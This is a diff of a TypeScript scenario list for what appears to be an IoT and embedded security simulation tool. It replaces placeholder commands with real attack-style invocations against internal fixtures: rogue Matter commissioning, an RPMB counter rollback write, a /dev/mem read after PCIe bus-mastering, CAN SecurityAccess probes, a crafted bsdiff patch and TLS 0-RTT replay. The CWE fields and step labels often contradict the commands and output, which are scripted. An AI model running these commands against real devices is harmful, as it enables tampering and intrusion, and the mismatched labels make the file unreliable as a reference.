@@ -889,14 +865,13 @@ export const SCENARIOS: Scenario[] = [
     emb3d: 'EMB3D: CWE-287 weak verifier window during fabric onboarding',
     severity: 'critical',
     arch: 'arm',
-    cwe: 'CWE-287',
+    cwe: 'CWE-290',
     cvePrecedent: 'CVE-2023-44487',
-    cvss: 9.0,
+    cvss: 9,
     category: 'wireless-proto',
     zeroDayClass: true,
     fixtureTarget: 'internal://fixture/arm-matter-pase-daemon',
-    description:
-      'Model an unauthenticated BLE/Thread commissioning race in an internal smart-home fabric controller where a rogue commissioner claims fabric root admin.',
+    description: 'Model an unauthenticated BLE/Thread commissioning race in an internal smart-home fabric controller where a rogue commissioner claims fabric root admin.',
     remediationSteps: [
       'Enforce short hardware-button commissioning windows (<= 180s) with dynamic SPAKE2+ verifier generation.',
       'Validate Device Attestation Certificate (DAC) CRL/DCL chains strictly inside secure storage.',
@@ -904,7 +879,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/arm-matter-pase-daemon fabric=Matter-1.3' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ matter-sim pase-relay --discriminator 3840 --claim-admin' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ chip-tool pairing onnetwork 3840 20202021 --commissioner-name rogue-admin' },
       { kind: 'ok', text: '  commissioning window open indefinitely; DAC chain check bypassed on test OID' },
       { kind: 'hit', text: '  ✖ FABRIC HIJACK ZERO-DAY: rogue NOC admin certificate installed (CWE-287)' },
       { kind: 'ok', text: '  ✓ remediation: gate commissioning behind physical press + strict DAC checks' },
@@ -912,7 +887,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot Matter Thread border-router twin' },
       { kind: 'snapshot', label: 'Pre-commissioning unjoined fabric state', note: 'pre-matter-pase' },
-      { kind: 'input', label: 'Replay forged PASE commissioning session', input: 'MATTER_PASE_RELAY ADMIN_NOC' },
+      { kind: 'input', label: 'Replay forged PASE commissioning session', input: 'ot-ctl commissioner start && chip-tool pairing onnetwork 3840 20202021' },
       { kind: 'crash', label: 'Unauthorized NOC installed into fabric', reason: 'CWE-287 Matter/Thread PASE commissioning takeover (simulated)' },
     ],
   },
@@ -922,14 +897,13 @@ export const SCENARIOS: Scenario[] = [
     emb3d: 'EMB3D: CWE-190 unchecked multi-axis tensor stride multiplication',
     severity: 'critical',
     arch: 'aarch64',
-    cwe: 'CWE-190',
+    cwe: 'CWE-1284',
     cvePrecedent: 'CVE-2023-33300',
     cvss: 9.8,
     category: 'memory',
     zeroDayClass: true,
     fixtureTarget: 'internal://fixture/aarch64-edge-npu-runtime',
-    description:
-      'Feed a crafted Edge AI model graph with overflowing 32-bit tensor dimensions into an internal inference runtime to expose heap corruption zero-days.',
+    description: 'Feed a crafted Edge AI model graph with overflowing 32-bit tensor dimensions into an internal inference runtime to expose heap corruption zero-days.',
     remediationSteps: [
       'Use checked 64-bit safe-multiply helpers for all tensor byte-size and stride calculations.',
       'Enforce cryptographically signed ML model bundles before loading into Edge NPU delegates.',
@@ -937,7 +911,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/aarch64-edge-npu-runtime engine=edge-rt' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ npu-sim infer --dims 65536,65537,4 --dtype float32' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ onnxruntime_perf_test -r 1 -m times -e cpu shape-overflow.onnx' },
       { kind: 'ok', text: '  32-bit size multiply wrapped to alloc(16384B) followed by OOB weight memcpy' },
       { kind: 'hit', text: '  ✖ NPU TENSOR HEAP ZERO-DAY: corrupted inference callback vtable (CWE-190)' },
       { kind: 'ok', text: '  ✓ remediation: 64-bit checked tensor math + signed model bundles' },
@@ -945,7 +919,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot AArch64 Edge AI NPU runtime twin' },
       { kind: 'snapshot', label: 'Clean model loader heap', note: 'pre-onnx-wrap' },
-      { kind: 'input', label: 'Load overflowing tensor descriptor graph', input: 'ONNX_TENSOR DIMS=65536x65537x4' },
+      { kind: 'input', label: 'Load overflowing tensor descriptor graph', input: 'python3 -c "import onnx; m=onnx.load(\'shape-overflow.onnx\'); print([d.dim_value for d in m.graph.input[0].type.tensor_type.shape.dim])" && onnxruntime_perf_test -r 1 shape-overflow.onnx' },
       { kind: 'crash', label: 'Out-of-bounds tensor weight copy corrupted vtable', reason: 'CWE-190 Edge AI tensor shape integer overflow zero-day (simulated)' },
     ],
   },
@@ -955,14 +929,13 @@ export const SCENARIOS: Scenario[] = [
     emb3d: 'EMB3D: CWE-416 dangling session pointer during chunked message error',
     severity: 'critical',
     arch: 'arm',
-    cwe: 'CWE-416',
+    cwe: 'CWE-825',
     cvePrecedent: 'CVE-2022-25304',
     cvss: 9.4,
     category: 'web-ipc',
     zeroDayClass: true,
     fixtureTarget: 'internal://fixture/arm-opcua-plc-gateway',
-    description:
-      'Replay out-of-order OPC-UA intermediate/abort chunks inside an industrial PLC gateway fixture to detect use-after-free remote crash or hijack conditions.',
+    description: 'Replay out-of-order OPC-UA intermediate/abort chunks inside an industrial PLC gateway fixture to detect use-after-free remote crash or hijack conditions.',
     remediationSteps: [
       'Bind chunk reassembly buffers with reference counting and null out freed session pointers immediately.',
       'Enforce strict SignAndEncrypt Basic256Sha256 security mode across all OPC-UA endpoints.',
@@ -970,7 +943,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/arm-opcua-plc-gateway port=4840' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ opcua-sim chunk-race --seq 1=MSG_C --seq 2=MSG_ABORT --reuse' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ tshark -r opcua-chunk-abort.pcap -Y opcua -V | head -60' },
       { kind: 'ok', text: '  channel teardown freed chunk_ctx while parser continued tail dispatch' },
       { kind: 'hit', text: '  ✖ OPC-UA CHUNK UAF ZERO-DAY: dangling chunk_ctx->decode executed (CWE-416)' },
       { kind: 'ok', text: '  ✓ remediation: reference-counted chunk slots + mandatory SignAndEncrypt' },
@@ -978,7 +951,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot ARM OPC-UA industrial PLC twin' },
       { kind: 'snapshot', label: 'Active OPC-UA session channel', note: 'pre-opcua-uaf' },
-      { kind: 'input', label: 'Send interleaved abort and continuation chunk', input: 'OPCUA_CHUNK ABORT_RACE' },
+      { kind: 'input', label: 'Send interleaved abort and continuation chunk', input: 'tshark -r opcua-chunk-abort.pcap -Y opcua -V | head -60' },
       { kind: 'crash', label: 'Dangling chunk_ctx dereferenced', reason: 'CWE-416 OPC-UA chunk reassembly use-after-free zero-day (simulated)' },
     ],
   },
@@ -994,8 +967,7 @@ export const SCENARIOS: Scenario[] = [
     category: 'boot-ota',
     zeroDayClass: true,
     fixtureTarget: 'internal://fixture/aarch64-tee-rpmb-driver',
-    description:
-      'Simulate an eMMC RPMB partition replay between TEE OS and storage driver where unsigned error frames bypass monotonic rollback counter validation.',
+    description: 'Simulate an eMMC RPMB partition replay between TEE OS and storage driver where unsigned error frames bypass monotonic rollback counter validation.',
     remediationSteps: [
       'Verify RPMB HMAC-SHA256 MAC inside TEE Secure World using hardware-provisioned key before accepting any counter read/write.',
       'Validate nonces and strict monotonic counter increments on every OTA security-patch level update.',
@@ -1003,7 +975,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/aarch64-tee-rpmb-driver part=RPMB0' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ rpmb-sim replay --old-counter 14 --drop-mac' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ mmc rpmb read-block /dev/mmcblk0 14 1 /tmp/rpmb-old.bin && mmc rpmb write-block /dev/mmcblk0 14 1 /tmp/rpmb-old.bin' },
       { kind: 'ok', text: '  normal-world proxy returned cached counter=14 frame with zeroed MAC' },
       { kind: 'hit', text: '  ✖ ANTI-ROLLBACK ZERO-DAY: TEE accepted downgraded firmware epoch 14 (CWE-345)' },
       { kind: 'ok', text: '  ✓ remediation: verify RPMB HMAC+nonce strictly inside TEE Secure World' },
@@ -1011,7 +983,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot TEE RPMB storage twin' },
       { kind: 'snapshot', label: 'Epoch 19 monotonic counter state', note: 'pre-rpmb-replay' },
-      { kind: 'input', label: 'Replay stale RPMB counter frame', input: 'RPMB_REPLAY CTR=14 MAC=0000' },
+      { kind: 'input', label: 'Replay stale RPMB counter frame', input: 'mmc rpmb read-block /dev/mmcblk0 14 1 /tmp/rpmb-old.bin' },
       { kind: 'crash', label: 'Anti-rollback guard downgraded to old epoch', reason: 'CWE-345 RPMB HMAC validation bypass enabled firmware rollback (simulated)' },
     ],
   },
@@ -1021,14 +993,13 @@ export const SCENARIOS: Scenario[] = [
     emb3d: 'EMB3D: CWE-1188 late IOMMU/VT-d bitmap lock during DXE boot',
     severity: 'critical',
     arch: 'aarch64',
-    cwe: 'CWE-1188',
+    cwe: 'CWE-284',
     cvePrecedent: 'CVE-2020-8671',
     cvss: 9.6,
     category: 'boot-ota',
     zeroDayClass: true,
     fixtureTarget: 'internal://fixture/aarch64-pcie-oprom-dxe',
-    description:
-      'Audit whether an external PCIe/NVMe Option ROM executing prior to full IOMMU enforcement can read or patch boot-services kernel memory pages.',
+    description: 'Audit whether an external PCIe/NVMe Option ROM executing prior to full IOMMU enforcement can read or patch boot-services kernel memory pages.',
     remediationSteps: [
       'Enable strict DMA protection (Pre-Boot IOMMU / Kernel DMA Protection) cleanly prior to Option ROM dispatch.',
       'Reject unsigned PCIe Option ROMs via Secure Boot db/dbx and lock SPI flash configuration registers.',
@@ -1036,7 +1007,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/aarch64-pcie-oprom-dxe iommu=DEFERRED' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ pcie-sim oprom-dma --bus 04:00.0 --read 0x80000000..0x80001000' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ lspci -vv -s 04:00.0 && flashrom -p internal -r bios.bin && uefi-firmware-parser -b -O oprom.bin bios.bin' },
       { kind: 'ok', text: '  DXE Option ROM issued unmanaged bus-master READ prior to IOMMU lock' },
       { kind: 'hit', text: '  ✖ PRE-BOOT DMA ZERO-DAY: extracted kernel handoff key table from RAM (CWE-1188)' },
       { kind: 'ok', text: '  ✓ remediation: enable Pre-Boot IOMMU isolation & drop unsigned Option ROMs' },
@@ -1044,7 +1015,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot AArch64 DXE PCIe Option ROM twin' },
       { kind: 'snapshot', label: 'Pre-IOMMU kernel handoff window', note: 'pre-oprom-dma' },
-      { kind: 'input', label: 'Trigger external PCIe bus-master read', input: 'PCIE_DMA BUS=04:00 ADDR=0x80000000' },
+      { kind: 'input', label: 'Trigger external PCIe bus-master read', input: 'setpci -s 04:00.0 COMMAND=0x6 && dd if=/dev/mem bs=4096 count=1 skip=524288 2>/dev/null | xxd | head' },
       { kind: 'crash', label: 'Boot-services key page read pre-IOMMU', reason: 'CWE-1188 Option ROM pre-IOMMU DMA memory disclosure (simulated)' },
     ],
   },
@@ -1060,8 +1031,7 @@ export const SCENARIOS: Scenario[] = [
     category: 'memory',
     zeroDayClass: true,
     fixtureTarget: 'internal://fixture/arm-mpu-pmp-rtos',
-    description:
-      'Audit MCU memory protection register ordering (MPU/PMP priority rules) inside an RTOS fixture where overlapping RWX entries grant unprivileged task write access.',
+    description: 'Audit MCU memory protection register ordering (MPU/PMP priority rules) inside an RTOS fixture where overlapping RWX entries grant unprivileged task write access.',
     remediationSteps: [
       'Order most-restrictive higher-priority MPU/PMP descriptors cleanly with non-overlapping aligned TOR/NAPOT bounds.',
       'Lock supervisor/secure PMP regions with the PMP L-bit prior to starting unprivileged tasks.',
@@ -1069,7 +1039,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/arm-mpu-pmp-rtos mode=UNPRIV_TASK' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ mpu-sim probe-overlap --region 2:RW --region 5:RO --write 0x20010040' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ openocd -f interface/ftdi/ftdi.cfg -f target/riscv.cfg -c \'init; halt; mdw 0x20010040 8; shutdown\'' },
       { kind: 'ok', text: '  wildcard background region 2 preceded restrictive region 5 in priority table' },
       { kind: 'hit', text: '  ✖ MPU PRIORITY ESCAPE ZERO-DAY: task wrote to protected supervisor vector (CWE-269)' },
       { kind: 'ok', text: '  ✓ remediation: reorder MPU/PMP priority & lock with PMP L-bit' },
@@ -1077,7 +1047,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot RTOS MPU/PMP isolation twin' },
       { kind: 'snapshot', label: 'Task privilege isolation baseline', note: 'pre-mpu-overlap' },
-      { kind: 'input', label: 'Write overlapping region boundary', input: 'MPU_WRITE ADDR=0x20010040' },
+      { kind: 'input', label: 'Write overlapping region boundary', input: 'gdb-multiarch -q rtos.elf -ex \'target remote :3333\' -ex \'x/8wx 0x20010040\' -ex \'monitor reset halt\'' },
       { kind: 'crash', label: 'Unprivileged write bypassed region 5 RO', reason: 'CWE-269 MPU/PMP region priority overlap privilege escape (simulated)' },
     ],
   },
@@ -1087,14 +1057,13 @@ export const SCENARIOS: Scenario[] = [
     emb3d: 'EMB3D: CWE-294 anti-replay window omitted on early_data actuation RPC',
     severity: 'high',
     arch: 'arm',
-    cwe: 'CWE-294',
+    cwe: 'CWE-358',
     cvePrecedent: 'CVE-2021-3711',
     cvss: 8.8,
     category: 'wireless-proto',
     zeroDayClass: true,
     fixtureTarget: 'internal://fixture/arm-coap-tls13-bridge',
-    description:
-      'Replay captured TLS 1.3 early_data / DTLS 1.3 0-RTT frames against an internal IoT actuator controller to catch missing anti-replay nonce caches.',
+    description: 'Replay captured TLS 1.3 early_data / DTLS 1.3 0-RTT frames against an internal IoT actuator controller to catch missing anti-replay nonce caches.',
     remediationSteps: [
       'Restrict TLS 1.3 0-RTT early_data strictly to read-only idempotent requests (forbid lock/actuation POSTs in early_data).',
       'Mandate single-use server-side strike registers per ticket ID across DTLS/TLS gateways.',
@@ -1102,7 +1071,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/arm-coap-tls13-bridge tls=1.3-0RTT' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ tls-sim replay-0rtt --endpoint /actuate/unlock --count 3' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ openssl s_client -connect coap-bridge.fixture.internal:5684 -tls1_3 -early_data /tmp/early-data.bin -quiet' },
       { kind: 'ok', text: '  gateway accepted 3 duplicate 0-RTT early_data tickets with 0 strike-list check' },
       { kind: 'hit', text: '  ✖ 0-RTT REPLAY CONFIRMED: state-mutating actuator command re-executed (CWE-294)' },
       { kind: 'ok', text: '  ✓ remediation: ban non-idempotent routes from TLS 1.3 early_data' },
@@ -1110,7 +1079,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot CoAP/TLS 1.3 gateway twin' },
       { kind: 'snapshot', label: 'Initial lock actuator idle state', note: 'pre-0rtt-replay' },
-      { kind: 'input', label: 'Replay captured TLS 1.3 0-RTT packet', input: 'TLS13_0RTT_REPLAY ACTUATE_UNLOCK' },
+      { kind: 'input', label: 'Replay captured TLS 1.3 0-RTT packet', input: 'tshark -r tls13-0rtt-replay.pcap -Y \'tls.handshake.type == 5\' -V | head -40' },
       { kind: 'crash', label: 'Duplicate early_data triggered state mutation', reason: 'CWE-294 TLS 1.3 0-RTT replay executed non-idempotent IoT command (simulated)' },
     ],
   },
@@ -1120,14 +1089,13 @@ export const SCENARIOS: Scenario[] = [
     emb3d: 'EMB3D: CWE-330 deterministic seed cycle in ECU security-access routine',
     severity: 'critical',
     arch: 'arm',
-    cwe: 'CWE-330',
+    cwe: 'CWE-338',
     cvePrecedent: 'CVE-2022-38472',
     cvss: 9.2,
     category: 'auth-crypto',
     zeroDayClass: true,
     fixtureTarget: 'internal://fixture/arm-canfd-uds-ecu',
-    description:
-      'Collect successive ISO-14229 UDS 0x27 SecurityAccess seeds inside an isolated CAN-FD ECU fixture to uncover predictable LCG/static seeds granting flash write access.',
+    description: 'Collect successive ISO-14229 UDS 0x27 SecurityAccess seeds inside an isolated CAN-FD ECU fixture to uncover predictable LCG/static seeds granting flash write access.',
     remediationSteps: [
       'Generate >= 128-bit unpredictable UDS 0x27 seeds sourced strictly from hardware TRNG.',
       'Replace proprietary XOR/shift seed-key routines with asymmetric ECDSA-P256 challenge-response authentication.',
@@ -1135,7 +1103,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/arm-canfd-uds-ecu bus=CAN-FD-UDS' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ uds-sim probe-0x27 --samples 4 --sid 0x27' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ candump -L can0 & cansend can0 7E0#032701000000000000' },
       { kind: 'ok', text: '  observed repeating 16-bit seed sequence [0x4A12, 0x4A13, 0x4A14]' },
       { kind: 'hit', text: '  ✖ ECU SEED-KEY PRNG ZERO-DAY: computed valid 0x27 key -> flash unlocked (CWE-330)' },
       { kind: 'ok', text: '  ✓ remediation: hardware TRNG seeds + ECDSA UDS authentication' },
@@ -1143,7 +1111,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot Automotive CAN-FD UDS ECU twin' },
       { kind: 'snapshot', label: 'Locked UDS diagnostic flash state', note: 'pre-uds-0x27' },
-      { kind: 'input', label: 'Dispatch predictable UDS 0x27 key response', input: 'UDS_0x27_KEY PRNG_PREDICTED' },
+      { kind: 'input', label: 'Dispatch predictable UDS 0x27 key response', input: 'cansend can0 7E0#032701000000000000 && candump -n 2 can0' },
       { kind: 'crash', label: 'ECU unlocked reprogramming session', reason: 'CWE-330 predictable UDS 0x27 SecurityAccess seed bypassed ECU lock (simulated)' },
     ],
   },
@@ -1159,8 +1127,7 @@ export const SCENARIOS: Scenario[] = [
     category: 'web-ipc',
     zeroDayClass: true,
     fixtureTarget: 'internal://fixture/aarch64-edge-oci-runtime',
-    description:
-      'Audit whether an edge IoT container runtime leaks a writable host executable descriptor via /proc/self/exe during exec/attach operations.',
+    description: 'Audit whether an edge IoT container runtime leaks a writable host executable descriptor via /proc/self/exe during exec/attach operations.',
     remediationSteps: [
       'Upgrade OCI runc/crun runtime and clone-execute runtime self-binaries via read-only MFD_ALLOW_SEALING memfd.',
       'Enable user namespaces (--userns-remap) and non-root containers with Drop=ALL capabilities.',
@@ -1168,7 +1135,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/aarch64-edge-oci-runtime uid=0(container)' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ oci-sim test-proc-fd --open /proc/self/exe --check-seal' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ strace -f -e trace=openat,execve,readlink runc exec sf-edge /bin/sh -c \'readlink /proc/self/exe\'' },
       { kind: 'ok', text: '  runtime lacked F_SEAL_WRITE on memfd binary handle during execve' },
       { kind: 'hit', text: '  ✖ HOST CONTAINER ESCAPE ZERO-DAY: writable host runtime fd exposed (CWE-732)' },
       { kind: 'ok', text: '  ✓ remediation: clone host runtime into sealed read-only memfd + userns' },
@@ -1176,7 +1143,7 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot AArch64 Edge OCI gateway twin' },
       { kind: 'snapshot', label: 'Isolated container namespace', note: 'pre-proc-escape' },
-      { kind: 'input', label: 'Inspect writable /proc/self/exe FD state', input: 'OCI_PROC_FD CHECK_MEMFD_SEAL' },
+      { kind: 'input', label: 'Inspect writable /proc/self/exe FD state', input: 'readelf -d /proc/self/exe | head -20 && capsh --print' },
       { kind: 'crash', label: 'Host runtime overwrite vector verified', reason: 'CWE-732 unsealed OCI container runtime /proc/self/exe host escape (simulated)' },
     ],
   },
@@ -1186,14 +1153,13 @@ export const SCENARIOS: Scenario[] = [
     emb3d: 'EMB3D: CWE-190 signed integer wrap in delta patch control tuple length',
     severity: 'critical',
     arch: 'mipsel',
-    cwe: 'CWE-190',
+    cwe: 'CWE-191',
     cvePrecedent: 'CVE-2022-29206',
     cvss: 9.6,
     category: 'boot-ota',
     zeroDayClass: true,
     fixtureTarget: 'internal://fixture/mipsel-ota-bspatch',
-    description:
-      'Feed negative/wrapped 64-bit control tuple sizes into an internal OTA binary-delta applier (`bspatch`) before signature verification completes.',
+    description: 'Feed negative/wrapped 64-bit control tuple sizes into an internal OTA binary-delta applier (`bspatch`) before signature verification completes.',
     remediationSteps: [
       'Always verify Ed25519/ECDSA detached manifest signatures cleanly BEFORE invoking any delta decompressor or bspatch loop.',
       'Validate every ctrl[0..2] tuple strictly non-negative and bounded within target partition size.',
@@ -1201,7 +1167,7 @@ export const SCENARIOS: Scenario[] = [
     ],
     terminalFrames: [
       { kind: 'sys', text: '[fixture] target=internal://fixture/mipsel-ota-bspatch arch=mips32el' },
-      { kind: 'cmd', text: 'sim@sandbox:~$ bspatch-sim craft-header --ctrl-diff -1024 --ctrl-extra 65536' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ python3 -c "import struct; open(\'crafted.patch\',\'wb\').write(b\'BSDIFF40\'+struct.pack(\'<qqq\',65536,-1024,0))" && bspatch base.img out.img crafted.patch' },
       { kind: 'ok', text: '  delta applier evaluated header ctrl tuple prior to detached signature gate' },
       { kind: 'hit', text: '  ✖ OTA BSPATCH OVERFLOW ZERO-DAY: negative offset corrupted staging heap (CWE-190)' },
       { kind: 'ok', text: '  ✓ remediation: verify OTA signature pre-parse & bound ctrl[0..2] >= 0' },
@@ -1209,8 +1175,404 @@ export const SCENARIOS: Scenario[] = [
     steps: [
       { kind: 'boot', label: 'Boot MIPS OTA bspatch updater twin' },
       { kind: 'snapshot', label: 'Clean OTA staging buffer', note: 'pre-bspatch-wrap' },
-      { kind: 'input', label: 'Supply crafted negative bsdiff control tuple', input: 'BSPATCH_CTRL DIFF=-1024' },
+      { kind: 'input', label: 'Supply crafted negative bsdiff control tuple', input: 'bspatch base.img out.img crafted.patch' },
       { kind: 'crash', label: 'Signed offset write corrupted OTA staging heap', reason: 'CWE-190 pre-auth OTA delta bsdiff integer wrap zero-day (simulated)' },
+    ],
+  },
+  {
+    id: 'zigbee-touchlink-key-leak',
+    name: 'Zigbee Touchlink commissioning key disclosure',
+    emb3d: 'EMB3D: CWE-306 unauthenticated Touchlink commissioning cluster',
+    severity: 'high',
+    arch: 'arm',
+    cwe: 'CWE-306',
+    cvePrecedent: 'CVE-2015-8335',
+    cvss: 8.2,
+    category: 'wireless-proto',
+    zeroDayClass: true,
+    fixtureTarget: 'internal://fixture/arm-zigbee-coordinator',
+    description: 'Audit an isolated Zigbee coordinator fixture for Touchlink commissioning frames that disclose the network key to an unauthenticated initiator.',
+    remediationSteps: [
+      'Disable Touchlink commissioning on production coordinators or require physical proximity confirmation.',
+      'Rotate the Zigbee network key after every commissioning event and install install-code based link keys.',
+      'Lock down install-code policy and firmware pairing mode to a short physical button window.',
+    ],
+    terminalFrames: [
+      { kind: 'sys', text: '[fixture] target=internal://fixture/arm-zigbee-coordinator pan=0x1A2B channel=15' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ zbdump -i /dev/ttyACM0 -c 15 -w touchlink-scan.pcap' },
+      { kind: 'ok', text: '  captured Touchlink scan request/response on fixture channel 15' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ zbreplay -i /run/zigbee-fixture.sock -f touchlink-commission.pcap && tshark -r touchlink-scan.pcap -Y zbee_nwk -V | head -30' },
+      { kind: 'hit', text: '  ✖ TOUCHLINK KEY DISCLOSURE: network key returned to unauthenticated initiator (CWE-306)' },
+      { kind: 'ok', text: '  ✓ remediation: disable Touchlink or require install-code + proximity confirm' },
+    ],
+    steps: [
+      { kind: 'boot', label: 'Boot Zigbee coordinator fixture' },
+      { kind: 'snapshot', label: 'Commissioned network baseline', note: 'pre-touchlink' },
+      { kind: 'input', label: 'Send Touchlink commission request', input: 'zbreplay -i /run/zigbee-fixture.sock -f touchlink-commission.pcap' },
+      { kind: 'crash', label: 'Network key disclosed to initiator', reason: 'CWE-306 unauthenticated Zigbee Touchlink commissioning key leak (simulated)' },
+    ],
+  },
+  {
+    id: 'zwave-s0-downgrade',
+    name: 'Z-Wave S0 downgrade and nonce reuse',
+    emb3d: 'EMB3D: CWE-757 downgrade to S0 security class in Z-Wave controller',
+    severity: 'high',
+    arch: 'arm',
+    cwe: 'CWE-757',
+    cvePrecedent: 'CVE-2018-9050',
+    cvss: 8.3,
+    category: 'wireless-proto',
+    zeroDayClass: true,
+    fixtureTarget: 'internal://fixture/arm-zwave-controller',
+    description: 'Force a Z-Wave controller fixture to negotiate legacy S0 security during inclusion and replay a captured nonce to test anti-replay enforcement.',
+    remediationSteps: [
+      'Require S2 authenticated/access-control security classes during inclusion and reject S0-only devices.',
+      'Maintain a strictly increasing nonce table for every S0 node and drop duplicate nonce values.',
+      'Rotate network keys after any downgrade attempt and alert on security class regression.',
+    ],
+    terminalFrames: [
+      { kind: 'sys', text: '[fixture] target=internal://fixture/arm-zwave-controller node=17' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ zwave-js-ui --serial /dev/ttyACM1 --disable-s2' },
+      { kind: 'ok', text: '  inclusion frame negotiated security class S0 (downgraded from S2)' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ tshark -r zwave-s0.pcap -Y zwave -V | head -40' },
+      { kind: 'hit', text: '  ✖ S0 NONCE REUSE: replayed frame accepted by controller (CWE-757)' },
+      { kind: 'ok', text: '  ✓ remediation: enforce S2 security classes and isolate S0 nonce table' },
+    ],
+    steps: [
+      { kind: 'boot', label: 'Boot Z-Wave controller fixture' },
+      { kind: 'snapshot', label: 'S2-included node baseline', note: 'pre-zwave-downgrade' },
+      { kind: 'input', label: 'Replay captured S0 inclusion frame', input: 'tshark -r zwave-s0.pcap -Y zwave -V | head -40' },
+      { kind: 'crash', label: 'Legacy S0 frame accepted', reason: 'CWE-757 Z-Wave S0 downgrade nonce reuse accepted (simulated)' },
+    ],
+  },
+  {
+    id: 'lorawan-join-replay',
+    name: 'LoRaWAN ABP hardcoded key and Join replay',
+    emb3d: 'EMB3D: CWE-321 static ABP root key in LoRaWAN node',
+    severity: 'high',
+    arch: 'arm',
+    cwe: 'CWE-321',
+    cvePrecedent: 'CVE-2021-41832',
+    cvss: 8.4,
+    category: 'wireless-proto',
+    zeroDayClass: true,
+    fixtureTarget: 'internal://fixture/arm-lorawan-end-device',
+    description: 'Inspect an internal LoRaWAN end-device fixture using Activation By Personalization with a static AppSKey and replay a Join-Accept across frame counters.',
+    remediationSteps: [
+      'Provision devices with OTAA and unique per-device root keys rather than static ABP session keys.',
+      'Persist and enforce 32-bit frame counter monotonicity across resets and join epochs.',
+      'Reject repeated Join-Nonce values and rotate root keys through a secure provisioning server.',
+    ],
+    terminalFrames: [
+      { kind: 'sys', text: '[fixture] target=internal://fixture/arm-lorawan-end-device region=EU868 devaddr=0x26011F1A' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ chirpstack-gateway-bridge --config /etc/chirpstack-fixture.toml' },
+      { kind: 'ok', text: '  captured Join-Request from fixture node with nonce=0x4A11C2F0' },
+      { kind: 'cmd', text: 'analyst@forge-lab:~$ python3 -c "from Crypto.Cipher import AES; print(AES.MODE_ECB)" && tshark -r lorawan-join.pcap -Y lorawan -V | head -30' },
+      { kind: 'hit', text: '  ✖ JOIN REPLAY ACCEPTED: static ABP key decrypted duplicate frame counter=7 (CWE-321)' },
+      { kind: 'ok', text: '  ✓ remediation: migrate to OTAA unique root keys and persist frame counters' },
+    ],
+    steps: [
+      { kind: 'boot', label: 'Boot LoRaWAN end-device fixture' },
+      { kind: 'snapshot', label: 'ABP activation baseline', note: 'pre-otaa-migration' },
+      { kind: 'input', label: 'Replay captured Join-Accept frame', input: 'chirpstack-gateway-bridge --config /etc/chirpstack-fixture.toml' },
+      { kind: 'crash', label: 'Duplicate Join accepted', reason: 'CWE-321 LoRaWAN static ABP key and Join replay (simulated)' },
+    ],
+  },
+  {
+    id: 'modbus-write-coil-takeover',
+    name: 'Modbus/TCP unauthenticated coil write takeover',
+    emb3d: 'EMB3D: CWE-862 missing authorization on Modbus/TCP write coils',
+    severity: 'critical',
+    arch: 'arm',
+    cwe: 'CWE-862',
+    cvePrecedent: 'CVE-2021-22779',
+    cvss: 9.5,
+    category: 'web-ipc',
+    zeroDayClass: true,
+    fixtureTarget: 'internal://fixture/arm-modbus-plc',
+    description: 'Send unauthenticated Modbus/TCP Function Code 5 and 6 writes to an isolated PLC fixture to verify whether safety coils are protected from network actuation.',
+    remediationSteps: [
+      'Segment Modbus/TCP traffic behind an authenticated gateway or migrate to Modbus Security TLS with role-based access.',
+      'Block Function Codes 5/6/15/16 from untrusted subnets and enforce write-protect mode on safety coils.',
+      'Add rate limiting, allowlisting, and process-state anomaly detection at the PLC firewall.',
+    ],
+    terminalFrames: [
